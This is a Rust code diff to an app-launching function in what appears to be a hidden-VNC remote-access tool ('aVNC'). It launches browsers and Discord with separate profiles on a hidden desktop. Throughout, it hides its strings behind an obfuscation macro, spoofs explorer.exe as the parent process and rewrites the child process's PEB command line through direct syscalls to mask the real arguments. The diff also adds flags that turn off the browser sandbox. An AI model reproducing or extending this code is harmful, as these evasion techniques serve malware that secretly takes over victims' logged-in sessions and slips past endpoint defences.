@@ -105,7 +105,11 @@ pub fn spawn_isolated_app(
         args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
         args.push(obf_macro::obf!("--no-first-run").as_str().to_string());
         args.push(obf_macro::obf!("--no-default-browser-check").as_str().to_string());
+        args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
+        args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-3d-apis").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-d3d11").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
         args.push(obf_macro::obf!("--password-store=basic").as_str().to_string());
@@ -114,14 +118,19 @@ pub fn spawn_isolated_app(
         args.push(obf_macro::obf!("--disable-background-networking").as_str().to_string());
         args.push(obf_macro::obf!("--disable-component-update").as_str().to_string());
         args.push(obf_macro::obf!("--disable-extensions").as_str().to_string());
-        args.push(obf_macro::obf!("--start-maximized").as_str().to_string());
+        args.push(obf_macro::obf!("--force-device-scale-factor=1").as_str().to_string());
     } else if prog_lower.contains("discord.exe") {
         let user_data = avnc_localappdata.join(obf_macro::obf!("Discord").as_str()).join(obf_macro::obf!("User Data").as_str());
         let _ = std::fs::create_dir_all(&user_data);
         args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
+        args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
+        args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-3d-apis").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu").as_str().to_string());
+        args.push(obf_macro::obf!("--disable-d3d11").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
+        args.push(obf_macro::obf!("--force-device-scale-factor=1").as_str().to_string());
     } else if prog_lower.contains(obf_macro::obf!("firefox.exe").as_str()) {
         let user_data = avnc_localappdata.join(obf_macro::obf!("Mozilla").as_str()).join(obf_macro::obf!("Firefox").as_str()).join(obf_macro::obf!("Profiles").as_str()).join(obf_macro::obf!("cumster").as_str());
         let _ = std::fs::create_dir_all(&user_data);
@@ -130,7 +139,9 @@ pub fn spawn_isolated_app(
         let prefs = "user_pref(\"layers.acceleration.disabled\", true);\n\
                      user_pref(\"gfx.direct2d.disabled\", true);\n\
                      user_pref(\"gfx.webrender.all\", false);\n\
-                     user_pref(\"gfx.webrender.software\", true);\n";
+                     user_pref(\"gfx.webrender.software\", true);\n\
+                     user_pref(\"layout.css.devPixelsPerPx\", \"1.0\");\n";
+
         let _ = std::fs::write(user_js_path, prefs);
 
         args.push(obf_macro::obf!("-no-remote").as_str().to_string());
@@ -155,42 +166,44 @@ pub fn spawn_isolated_app(
     dummy_cmdline_utf16.push(0);
     
     use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList, CREATE_SUSPENDED};
-    use windows::Win32::UI::WindowsAndMessaging::SW_SHOWMAXIMIZED;
+    use windows::Win32::UI::WindowsAndMessaging::SW_SHOWNORMAL;
     use windows::Win32::System::Threading::{PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, STARTUPINFOEXW};
     use windows::Win32::Foundation::BOOL;
     use windows::core::{PWSTR, PCWSTR};
 
     // 1. Find explorer.exe to spoof as parent
     let mut parent_handle: Option<HANDLE> = None;
-    unsafe {
-        use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
-        use windows::Win32::System::Threading::{OpenProcess, PROCESS_CREATE_PROCESS};
-        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-        if let Ok(snapshot) = snapshot
-            && !snapshot.is_invalid() {
-                let mut pe32 = PROCESSENTRY32W::default();
-                pe32.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
-                if Process32FirstW(snapshot, &mut pe32).is_ok() {
-                    loop {
-                        let name = String::from_utf16_lossy(&pe32.szExeFile);
-                        if name.starts_with(obf_macro::obf!("explorer.exe").as_str())
-                            && let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, BOOL(0), pe32.th32ProcessID) {
-                                parent_handle = Some(h);
+    if desktop_name.is_none() {
+        unsafe {
+            use windows::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
+            use windows::Win32::System::Threading::{OpenProcess, PROCESS_CREATE_PROCESS};
+            let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+            if let Ok(snapshot) = snapshot
+                && !snapshot.is_invalid() {
+                    let mut pe32 = PROCESSENTRY32W::default();
+                    pe32.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+                    if Process32FirstW(snapshot, &mut pe32).is_ok() {
+                        loop {
+                            let name = String::from_utf16_lossy(&pe32.szExeFile);
+                            if name.starts_with(obf_macro::obf!("explorer.exe").as_str())
+                                && let Ok(h) = OpenProcess(PROCESS_CREATE_PROCESS, BOOL(0), pe32.th32ProcessID) {
+                                    parent_handle = Some(h);
+                                    break;
+                                }
+                            if Process32NextW(snapshot, &mut pe32).is_err() {
                                 break;
                             }
-                        if Process32NextW(snapshot, &mut pe32).is_err() {
-                            break;
                         }
                     }
+                    let _ = CloseHandle(snapshot);
                 }
-                let _ = CloseHandle(snapshot);
-            }
+        }
     }
 
     let mut siex = STARTUPINFOEXW::default();
     siex.StartupInfo.cb = std::mem::size_of::<STARTUPINFOEXW>() as u32;
     siex.StartupInfo.dwFlags = STARTF_USESHOWWINDOW;
-    siex.StartupInfo.wShowWindow = SW_SHOWMAXIMIZED.0 as u16;
+    siex.StartupInfo.wShowWindow = SW_SHOWNORMAL.0 as u16;
     
     let mut _desk_utf16 = Vec::new();
     if let Some(dname) = desktop_name {
@@ -198,24 +211,28 @@ pub fn spawn_isolated_app(
         siex.StartupInfo.lpDesktop = PWSTR(_desk_utf16.as_mut_ptr());
     }
 
+    let is_virtual_desktop = desktop_name.is_some();
     let mut attr_size = 0;
-    unsafe {
-        let _ = InitializeProcThreadAttributeList(windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST::default(), 1, 0, &mut attr_size);
+    let mut attr_list = Vec::new();
+    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT;
+    if !is_virtual_desktop {
+        process_flags |= CREATE_SUSPENDED;
     }
-    
-    let mut attr_list = vec![0u8; attr_size];
-    let lp_attr_list = windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST(attr_list.as_mut_ptr() as *mut _);
-    
-    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT | CREATE_SUSPENDED;
-    
-    unsafe {
-        if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok()
-            && let Some(_h) = parent_handle
+
+    if !is_virtual_desktop && parent_handle.is_some() {
+        unsafe {
+            let _ = InitializeProcThreadAttributeList(windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST::default(), 1, 0, &mut attr_size);
+        }
+        attr_list = vec![0u8; attr_size];
+        let lp_attr_list = windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST(attr_list.as_mut_ptr() as *mut _);
+        unsafe {
+            if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok()
+                && let Some(ref h) = parent_handle
                 && UpdateProcThreadAttribute(
                     lp_attr_list,
                     0,
                     PROC_THREAD_ATTRIBUTE_PARENT_PROCESS as usize,
-                    Some(parent_handle.as_ref().unwrap_or(&HANDLE(0)) as *const _ as *const std::ffi::c_void),
+                    Some(h as *const _ as *const std::ffi::c_void),
                     std::mem::size_of::<HANDLE>(),
                     None,
                     None,
@@ -224,6 +241,7 @@ pub fn spawn_isolated_app(
                     process_flags |= windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT;
                     tracing::info!("{}", obf_macro::obf!("aVNC: PPID Spoofing enabled (parent: explorer.exe)").as_str());
                 }
+        }
     }
 
     let mut pi = PROCESS_INFORMATION::default();
@@ -231,7 +249,7 @@ pub fn spawn_isolated_app(
     let create_res = unsafe {
         CreateProcessW(
             PCWSTR(resolved_program_utf16.as_ptr()),
-            PWSTR(dummy_cmdline_utf16.as_mut_ptr()),
+            PWSTR(if is_virtual_desktop { cmdline_utf16.as_mut_ptr() } else { dummy_cmdline_utf16.as_mut_ptr() }),
             None,
             None,
             BOOL(0),
@@ -248,99 +266,110 @@ pub fn spawn_isolated_app(
     }
     
     if process_flags & windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT != windows::Win32::System::Threading::PROCESS_CREATION_FLAGS(0) {
+        let lp_attr_list = windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST(attr_list.as_mut_ptr() as *mut _);
         unsafe { DeleteProcThreadAttributeList(lp_attr_list); }
     }
     
     create_res.map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
     
-    unsafe {
-        // PEB Spoofing for Command Line
-        use windows::Win32::System::Diagnostics::Debug::{ReadProcessMemory, WriteProcessMemory};
-        use windows::Win32::System::Memory::{VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_READWRITE};
-        
-        let ssn = syscalls::syscalls::get_ssn_by_name(obf_macro::obf!("NtQueryInformationProcess").as_str());
-        if ssn != 0 {
-            let stub = syscalls::syscalls::create_syscall_stub(ssn);
-            if !stub.is_null() {
-                let nt_query_information_process: unsafe extern "system" fn(
-                    HANDLE, u32, *mut std::ffi::c_void, u32, *mut u32
-                ) -> i32 = std::mem::transmute(stub);
+    if !is_virtual_desktop {
+        unsafe {
+            // PEB Spoofing for Command Line
+            use windows::Win32::System::Diagnostics::Debug::{ReadProcessMemory, WriteProcessMemory};
+            use windows::Win32::System::Memory::{VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_READWRITE};
+            
+            let ssn = syscalls::syscalls::get_ssn_by_name(obf_macro::obf!("NtQueryInformationProcess").as_str());
+            if ssn != 0 {
+                let stub = syscalls::syscalls::create_syscall_stub(ssn);
+                if !stub.is_null() {
+                    let nt_query_information_process: unsafe extern "system" fn(
+                        HANDLE, u32, *mut std::ffi::c_void, u32, *mut u32
+                    ) -> i32 = std::mem::transmute(stub);
 
-                let mut pbi = syscalls::PROCESS_BASIC_INFORMATION {
-                    exit_status: 0,
-                    _padding1: 0,
-                    peb_base_address: std::ptr::null_mut(),
-                    affinity_mask: 0,
-                    base_priority: 0,
-                    _padding2: 0,
-                    unique_process_id: 0,
-                    inherited_from_unique_process_id: 0,
-                };
-                
-                let mut ret_len = 0;
-                let status = nt_query_information_process(
-                    pi.hProcess,
-                    0, // ProcessBasicInformation
-                    &mut pbi as *mut _ as *mut std::ffi::c_void,
-                    std::mem::size_of::<syscalls::PROCESS_BASIC_INFORMATION>() as u32,
-                    &mut ret_len,
-                );
+                    let mut pbi = syscalls::PROCESS_BASIC_INFORMATION {
+                        exit_status: 0,
+                        _padding1: 0,
+                        peb_base_address: std::ptr::null_mut(),
+                        affinity_mask: 0,
+                        base_priority: 0,
+                        _padding2: 0,
+                        unique_process_id: 0,
+                        inherited_from_unique_process_id: 0,
+                    };
+                    
+                    let mut ret_len = 0;
+                    let status = nt_query_information_process(
+                        pi.hProcess,
+                        0, // ProcessBasicInformation
+                        &mut pbi as *mut _ as *mut std::ffi::c_void,
+                        std::mem::size_of::<syscalls::PROCESS_BASIC_INFORMATION>() as u32,
+                        &mut ret_len,
+                    );
 
-                if status >= 0 && !pbi.peb_base_address.is_null() {
-                    let mut peb = std::mem::MaybeUninit::<syscalls::PEB>::uninit();
-                    let mut bytes_read = 0;
-                    if ReadProcessMemory(pi.hProcess, pbi.peb_base_address as *const _, peb.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::PEB>(), Some(&mut bytes_read)).is_ok() {
-                        let peb = peb.assume_init();
-                        if !peb.process_parameters.is_null() {
-                            let mut params = std::mem::MaybeUninit::<syscalls::RTL_USER_PROCESS_PARAMETERS>::uninit();
-                            if ReadProcessMemory(pi.hProcess, peb.process_parameters as *const _, params.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::RTL_USER_PROCESS_PARAMETERS>(), Some(&mut bytes_read)).is_ok() {
-                                let mut params = params.assume_init();
-                                
-                                let real_byte_len = ((cmdline_utf16.len() - 1) * 2) as u16;
-                                let mut bytes_written = 0;
-                                
-                                // SOTA Memory Allocation for real command line
-                                let alloc_size = real_byte_len as usize + 2;
-                                let new_cmdline_mem = VirtualAllocEx(pi.hProcess, None, alloc_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-                                
-                                if !new_cmdline_mem.is_null() {
-                                    let _ = WriteProcessMemory(
-                                        pi.hProcess,
-                                        new_cmdline_mem,
-                                        cmdline_utf16.as_ptr() as *const _,
-                                        alloc_size,
-                                        Some(&mut bytes_written)
-                                    );
+                    if status >= 0 && !pbi.peb_base_address.is_null() {
+                        let mut peb = std::mem::MaybeUninit::<syscalls::PEB>::uninit();
+                        let mut bytes_read = 0;
+                        if ReadProcessMemory(pi.hProcess, pbi.peb_base_address as *const _, peb.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::PEB>(), Some(&mut bytes_read)).is_ok() {
+                            let peb = peb.assume_init();
+                            if !peb.process_parameters.is_null() {
+                                let mut params = std::mem::MaybeUninit::<syscalls::RTL_USER_PROCESS_PARAMETERS>::uninit();
+                                if ReadProcessMemory(pi.hProcess, peb.process_parameters as *const _, params.as_mut_ptr() as *mut _, std::mem::size_of::<syscalls::RTL_USER_PROCESS_PARAMETERS>(), Some(&mut bytes_read)).is_ok() {
+                                    let mut params = params.assume_init();
                                     
-                                    params.command_line.buffer = new_cmdline_mem as *mut u16;
-                                    params.command_line.length = real_byte_len;
-                                    params.command_line.maximum_length = real_byte_len + 2;
+                                    let real_byte_len = ((cmdline_utf16.len() - 1) * 2) as u16;
+                                    let mut bytes_written = 0;
                                     
-                                    // Overwrite the UNICODE_STRING inside RTL_USER_PROCESS_PARAMETERS
-                                    let p_cmdline = peb.process_parameters as usize + 0x70; // Offset of CommandLine in x64
-                                    let _ = WriteProcessMemory(
-                                        pi.hProcess,
-                                        p_cmdline as *mut _,
-                                        &params.command_line as *const _ as *const _,
-                                        std::mem::size_of::<syscalls::UNICODE_STRING>(),
-                                        Some(&mut bytes_written)
-                                    );
-                                    tracing::info!("aVNC: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
+                                    // SOTA Memory Allocation for real command line
+                                    let alloc_size = real_byte_len as usize + 2;
+                                    let new_cmdline_mem = VirtualAllocEx(pi.hProcess, None, alloc_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+                                    
+                                    if !new_cmdline_mem.is_null() {
+                                        let _ = WriteProcessMemory(
+                                            pi.hProcess,
+                                            new_cmdline_mem,
+                                            cmdline_utf16.as_ptr() as *const _,
+                                            alloc_size,
+                                            Some(&mut bytes_written)
+                                        );
+                                        
+                                        params.command_line.buffer = new_cmdline_mem as *mut u16;
+                                        params.command_line.length = real_byte_len;
+                                        params.command_line.maximum_length = real_byte_len + 2;
+                                        
+                                        // Overwrite the UNICODE_STRING inside RTL_USER_PROCESS_PARAMETERS
+                                        let p_cmdline = peb.process_parameters as usize + 0x70; // Offset of CommandLine in x64
+                                        let _ = WriteProcessMemory(
+                                            pi.hProcess,
+                                            p_cmdline as *mut _,
+                                            &params.command_line as *const _ as *const _,
+                                            std::mem::size_of::<syscalls::UNICODE_STRING>(),
+                                            Some(&mut bytes_written)
+                                        );
+                                        tracing::info!("aVNC: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
+                                    }
                                 }
                             }
                         }
                     }
+                    let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
                 }
-                let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
             }
+            
+            if let Some(job) = job_guard.handle {
+                let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+            }
+            let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
+            let _ = CloseHandle(pi.hThread);
+            let _ = CloseHandle(pi.hProcess);
         }
-        
-        if let Some(job) = job_guard.handle {
-            let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+    } else {
+        unsafe {
+            if let Some(job) = job_guard.handle {
+                let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+            }
+            let _ = CloseHandle(pi.hThread);
+            let _ = CloseHandle(pi.hProcess);
         }
-        let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
-        let _ = CloseHandle(pi.hThread);
-        let _ = CloseHandle(pi.hProcess);
     }
 
     Ok((pi.dwProcessId, avnc_profile_dir))
